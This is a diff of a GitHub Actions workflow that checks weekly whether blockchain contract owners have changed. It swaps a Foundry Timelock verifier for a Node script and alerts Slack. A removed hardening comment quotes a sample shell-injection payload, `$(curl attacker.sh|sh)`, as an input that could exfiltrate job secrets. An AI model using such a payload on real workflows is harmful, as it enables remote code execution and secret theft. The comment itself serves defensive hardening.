@@ -1,24 +1,16 @@
 name: Governance drift check
 
-# Weekly verification that every platform contract is still owned by the
-# TimelockController (and that the Safe still holds PROPOSER + EXECUTOR
-# roles on that Timelock). Catches:
-#   - a Safe proposal that accidentally re-pointed ownership somewhere else
-#   - a legitimate Timelock rotation that left this repo's env stale
-#   - an attacker with a compromised key silently calling transferOwnership
+# Weekly check that no Sepolia contract has changed owner. The expected owner is
+# recorded in scripts/check-contract-owners.mjs: today the deployer wallet, later
+# the Timelock. Catches a leaked key or a mistaken transferOwnership.
 #
-# When the drift check fails, the workflow fails + uploads the forge log
-# as an artifact. Pair this with a Slack notification on workflow_run for
-# SEV1 paging (see docs/incident-response.md § Governance drift).
+# To check a Safe + Timelock handover itself, including the Safe's roles, run
+# apps/contracts/script/VerifyMultisigTransfer.s.sol by hand
+# (docs/governance-transition.md).
 #
-# Prerequisites:
-#   Repo secrets:
-#     - BASE_RPC_URL           Base mainnet RPC (or testnet URL)
-#     - TIMELOCK_ADDRESS       Expected owner of every target
-#     - SAFE_ADDRESS           Expected PROPOSER + EXECUTOR on the timelock
-#   Repo vars (optional, override per-contract addresses):
-#     - UNIVERSE_MANAGER, LOAR_TOKEN_ADDRESS, IDENTITY_NFT_ADDRESS, ...
-#     (see apps/contracts/script/VerifyMultisigTransfer.s.sol for the full list)
+# Optional repo secrets:
+#   - SEPOLIA_RPC_URL        Used before the public RPC endpoints
+#   - OPS_SLACK_WEBHOOK_URL  Notified when an owner changes
 
 on:
   schedule:
@@ -26,115 +18,54 @@ on:
     # peaks. Shift as needed for your on-call rotation.
     - cron: '0 15 * * 1'
   workflow_dispatch:
-    inputs:
-      rpc_url:
-        description: 'RPC URL (overrides BASE_RPC_URL secret)'
-        required: false
-        type: string
 
-# Read-only check — reads chain state via RPC, uploads a log artifact. No
-# repo write credentials needed.
+# Read-only: reads chain state over RPC.
 permissions:
   contents: read
 
 jobs:
   verify-governance:
+    name: Verify contract owners
     runs-on: ubuntu-latest
-    # Not a deploy job — no write credentials needed. Fail fast if the env
-    # is missing the critical pieces.
     timeout-minutes: 10
     steps:
-      - name: Checkout repo
-        uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4
+      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4
 
-      - name: Install Foundry
-        uses: foundry-rs/foundry-toolchain@908c540300062bd5a7e473851cdb4282204cee09 # v1
+      - uses: actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020 # v4
         with:
-          version: stable
+          node-version: 20
 
-      - name: Run VerifyMultisigTransfer script
+      - name: Check owners
+        id: owners
         env:
-          # VerifyMultisigTransfer.s.sol reads every contract address +
-          # TIMELOCK_ADDRESS + SAFE_ADDRESS from env. Failure = drift.
-          TIMELOCK_ADDRESS: ${{ secrets.TIMELOCK_ADDRESS }}
-          SAFE_ADDRESS: ${{ secrets.SAFE_ADDRESS }}
-          UNIVERSE_MANAGER: ${{ vars.UNIVERSE_MANAGER }}
-          LOAR_TOKEN_ADDRESS: ${{ vars.LOAR_TOKEN_ADDRESS }}
-          IDENTITY_NFT_ADDRESS: ${{ vars.IDENTITY_NFT_ADDRESS }}
-          FEE_LOCKER_ADDRESS: ${{ vars.FEE_LOCKER_ADDRESS }}
-          SPLIT_ROUTER_ADDRESS: ${{ vars.SPLIT_ROUTER_ADDRESS }}
-          REVENUE_MODULE_FACTORY: ${{ vars.REVENUE_MODULE_FACTORY }}
-          LOAR_FAUCET_ADDRESS: ${{ vars.LOAR_FAUCET_ADDRESS }}
-          SLOP_MARKET_ADDRESS: ${{ vars.SLOP_MARKET_ADDRESS }}
-          PAYMENT_ROUTER_ADDRESS: ${{ vars.PAYMENT_ROUTER_ADDRESS }}
-          RIGHTS_REGISTRY_ADDRESS: ${{ vars.RIGHTS_REGISTRY_ADDRESS }}
-          CANON_MARKETPLACE_ADDRESS: ${{ vars.CANON_MARKETPLACE_ADDRESS }}
-          CREDIT_MANAGER_ADDRESS: ${{ vars.CREDIT_MANAGER_ADDRESS }}
-          AD_PLACEMENT_ADDRESS: ${{ vars.AD_PLACEMENT_ADDRESS }}
-          SUBSCRIPTION_MANAGER_ADDRESS: ${{ vars.SUBSCRIPTION_MANAGER_ADDRESS }}
-          LICENSING_REGISTRY_ADDRESS: ${{ vars.LICENSING_REGISTRY_ADDRESS }}
-          COLLAB_MANAGER_ADDRESS: ${{ vars.COLLAB_MANAGER_ADDRESS }}
-          ANALYTICS_REGISTRY_ADDRESS: ${{ vars.ANALYTICS_REGISTRY_ADDRESS }}
-          LAUNCHPAD_STAKING_ADDRESS: ${{ vars.LAUNCHPAD_STAKING_ADDRESS }}
-          STORY_BOUNTIES_ADDRESS: ${{ vars.STORY_BOUNTIES_ADDRESS }}
-          ESCROW_ADDRESS: ${{ vars.ESCROW_ADDRESS }}
-          LOAR_BURNER_ADDRESS: ${{ vars.LOAR_BURNER_ADDRESS }}
-          REMIX_FEES_ADDRESS: ${{ vars.REMIX_FEES_ADDRESS }}
-          CONTENT_LICENSING_ADDRESS: ${{ vars.CONTENT_LICENSING_ADDRESS }}
-          EPISODE_EDITION_BEACON: ${{ vars.EPISODE_EDITION_BEACON }}
-          CHARACTER_NFT_BEACON: ${{ vars.CHARACTER_NFT_BEACON }}
-          ENTITY_NFT_BEACON: ${{ vars.ENTITY_NFT_BEACON }}
-          ENTITY_EDITION_BEACON: ${{ vars.ENTITY_EDITION_BEACON }}
-          EPISODE_NFT_BEACON: ${{ vars.EPISODE_NFT_BEACON }}
-          # Hardened: pass workflow_dispatch input through an env var rather
-          # than interpolating it directly into shell. Without this, an
-          # operator with workflow-dispatch permission could supply
-          # `$(curl attacker.sh|sh)` as `rpc_url` and exfiltrate every
-          # secret exposed to this job (TIMELOCK_ADDRESS, SAFE_ADDRESS,
-          # OPS_SLACK_WEBHOOK_URL).
-          RPC_URL_INPUT: ${{ inputs.rpc_url }}
-          BASE_RPC_URL_SECRET: ${{ secrets.BASE_RPC_URL }}
-        working-directory: apps/contracts
+          SEPOLIA_RPC_URL: ${{ secrets.SEPOLIA_RPC_URL }}
         run: |
-          RPC_URL="${RPC_URL_INPUT:-$BASE_RPC_URL_SECRET}"
-          # Whitelist: must parse as an https URL. Rejects shell-metachar
-          # payloads, non-https schemes, and empty values.
-          if ! printf '%s' "$RPC_URL" | grep -Eq '^https://[A-Za-z0-9.-]+(:[0-9]+)?(/[A-Za-z0-9._~:/?#@!$&+,;=%-]*)?$'; then
-            echo "::error::RPC_URL is empty or not a valid https URL."
-            exit 1
-          fi
-          if [ -z "$TIMELOCK_ADDRESS" ]; then
-            echo "::error::TIMELOCK_ADDRESS secret is not set — cannot verify drift without a known good owner."
-            exit 1
-          fi
-
-          # Capture both stdout and exit code so we can upload the full log.
           set +e
-          forge script script/VerifyMultisigTransfer.s.sol \
-            --rpc-url "$RPC_URL" \
-            -vv 2>&1 | tee verify-output.txt
-          STATUS=${PIPESTATUS[0]}
+          node scripts/check-contract-owners.mjs > owners.md
+          STATUS=$?
           set -e
+          cat owners.md | tee -a "$GITHUB_STEP_SUMMARY"
 
-          if [ "$STATUS" -ne 0 ]; then
-            echo "::error::Governance drift detected — one or more contracts are no longer owned by the Timelock."
-            echo "::error::See verify-output.txt artifact and docs/incident-response.md § Governance drift."
+          # 1 = an owner changed (SEV1). Anything else means we could not check,
+          # which must not page anyone as drift.
+          if [ "$STATUS" -eq 1 ] && [ -s owners.md ]; then
+            echo "drift=1" >> "$GITHUB_OUTPUT"
+            echo "::error::Governance drift: a contract has an unexpected owner. See the run summary and docs/incident-response.md § Governance drift."
+            exit 1
+          elif [ "$STATUS" -ne 0 ]; then
+            echo "::error::Could not check contract owners. This is not evidence of drift; re-run the job."
             exit 1
           fi
 
-      - name: Upload verifier output
-        if: always()
-        uses: actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02 # v4
-        with:
-          name: verify-output
-          path: apps/contracts/verify-output.txt
-          retention-days: 90
-
-      - name: Notify Slack on failure
-        if: failure() && env.OPS_SLACK_WEBHOOK_URL != ''
+      - name: Notify Slack on drift
+        if: failure() && steps.owners.outputs.drift == '1'
         env:
           OPS_SLACK_WEBHOOK_URL: ${{ secrets.OPS_SLACK_WEBHOOK_URL }}
         run: |
-          curl -X POST -H 'Content-Type: application/json' \
-            --data '{"text":":rotating_light: *SEV1 candidate — governance drift detected*\nOne or more LOAR contracts no longer owned by the Timelock. See run: ${{ github.server_url }}/${{ github.repository }}/actions/runs/${{ github.run_id }}"}' \
+          if [ -z "$OPS_SLACK_WEBHOOK_URL" ]; then
+            echo "OPS_SLACK_WEBHOOK_URL is not set, so nobody was notified on Slack."
+            exit 0
+          fi
+          curl -fsS -X POST -H 'Content-Type: application/json' \
+            --data '{"text":":rotating_light: *SEV1 candidate — governance drift detected*\nA LOAR contract on Sepolia has an unexpected owner. See run: ${{ github.server_url }}/${{ github.repository }}/actions/runs/${{ github.run_id }}"}' \
             "$OPS_SLACK_WEBHOOK_URL"
